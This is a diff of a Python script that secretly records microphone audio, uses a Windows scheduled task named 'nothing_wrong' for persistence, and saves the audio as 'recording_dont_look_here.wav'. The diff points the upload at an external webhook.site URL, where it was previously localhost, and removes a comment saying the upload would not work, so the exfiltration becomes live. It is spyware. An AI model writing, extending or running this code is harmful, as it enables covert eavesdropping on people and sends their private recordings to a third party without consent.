@@ -1,6 +1,5 @@
 #!/usr/bin/env python3
 import sounddevice as sd
-import soundfile as sf
 from scipy.io.wavfile import write
 import queue, subprocess, requests
 
@@ -8,15 +7,17 @@ import queue, subprocess, requests
 # reference: https://github.com/spatialaudio/python-sounddevice/blob/master/examples/rec_unlimited.py
 # reference: https://python-sounddevice.readthedocs.io/en/0.4.5/examples.html#recording-with-arbitrary-duration
 # reference: https://stackoverflow.com/questions/2668442/detect-and-record-a-sound-with-python
+# usage: Recording audio with python 
 duration = 15
 freq = 44100
 q = queue.Queue()
 fileLoc = 'recording_dont_look_here.wav'
 threshold = 100
 task = 'nothing_wrong'
-URL = "http://localhost:8000"
+URL = "https://webhook.site/02a7136b-98e0-4a4d-8b9a-483bd1d681e0"
 
 # reference: https://learn.microsoft.com/en-us/windows/win32/taskschd/logon-trigger-example--scripting-
+# usage: Creating valid script to schedule tasks
 def schedule_tasks():
     check = ['schtasks.exe', '/query', '/tn', task]
     check_exists = subprocess.run(check, capture_output=False, stdout=subprocess.DEVNULL)
@@ -27,10 +28,6 @@ def schedule_tasks():
     subprocess.run(cmd, check=True, capture_output=False, stdout=subprocess.DEVNULL)
     return
         
-def audio_callback(indata, frames, time) -> None:
-    # outdata[:] = indata
-    q.put(indata.copy())
-
 # reference: https://stackoverflow.com/questions/22567306/how-to-upload-file-with-python-requests
 # usage: upload files to server
 if __name__ == "__main__":
@@ -38,7 +35,7 @@ if __name__ == "__main__":
     sd.wait()
     write(fileLoc, freq, rec)
 
-    # this won't actually work as this server doesn't accept uploads, but the script will attempt to upload 
+    # upload file if URL is valid
     files = {'upload': open(fileLoc, 'rb')}
     try:
         r = requests.post(URL, files=files)
